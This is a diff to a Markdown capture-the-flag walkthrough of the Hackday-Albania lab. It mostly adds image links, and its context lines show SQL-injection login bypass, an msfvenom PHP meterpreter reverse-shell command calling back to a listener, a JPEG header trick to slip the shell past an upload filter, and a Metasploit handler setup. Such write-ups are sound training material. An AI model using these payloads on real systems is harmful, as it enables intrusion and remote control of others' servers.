@@ -75,7 +75,10 @@ OS and Service detection performed. Please report any incorrect results at https
 ```
 SSH doesn't give us anything interesting but we've got a website on port 8008, the main website doesn't seem to give us anything useful (although entertaining).
 
-[image 000]
+![image000](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image_000.png)
+
+Translated text:
+If I am, I know where to go;)
 
 Nmap was nice enough to point out the crazy entries in the robots.txt file. Lets grab the file and parse out the directories to use it in a bruteforce list.
 	
@@ -175,11 +178,13 @@ Requests/sec.: 36.52604
 
 Looks like “/unisxcudkqjydw/” is our winner.
 
-[image00]
+![image00](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image00.png)
+
 
 Adding /vulnbank/ to the end of the URL gives us a directory listing which leads us to…..
 
-[image01]
+![image01](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image01.png)
+
 
 A wonderful login screen! 
 
@@ -192,7 +197,8 @@ So I’m sure upon seeing this screen everyone’s gut instinct is immediately t
 
 Let’s try putting in a single quote.
 
-[image02]
+![image02](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image02.png)
+
 
 
 
@@ -201,7 +207,8 @@ Looks like SQL injection is the way to go. I tried some variations of ` ‘ OR 1
 
 Finally I tried something I thought had 0 chance of working, ` OR ‘a’=’a’ -- `. Lo and behold:
 
-[image03]
+![image04](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image04.png)
+
 
 Looks like we have a file upload to tinker with.
 
@@ -210,7 +217,8 @@ Looks like we have a file upload to tinker with.
 
 Playing with the ticket we get greeted by:
 
-[image04]
+![image06](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image06.png)
+
 
 ```
 msfvenom -p php/meterpreter/reverse_tcp LPORT=4444 LHOST=192.168.56.101 -f raw -o shell.php
@@ -220,12 +228,13 @@ cp shell.php shell.jpg
 ```
 In case the file load checks for the headers  I added  "JFIF\x00" to the beginning of the payload for good measure.
 
-[image05]
-[image06]
+![image05](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image05.png)<br/>
+![image03](https://raw.githubusercontent.com/DavidBrosnan/Walkthroughs/master/images/Hackday-Albania/image03.png)
+
 
 Now lets fire up msfconsole and start up a handler
 
-
+ 
 ```
 msf > use exploit/multi/handler
 msf exploit(handler) > set LHOST 192.168.56.101
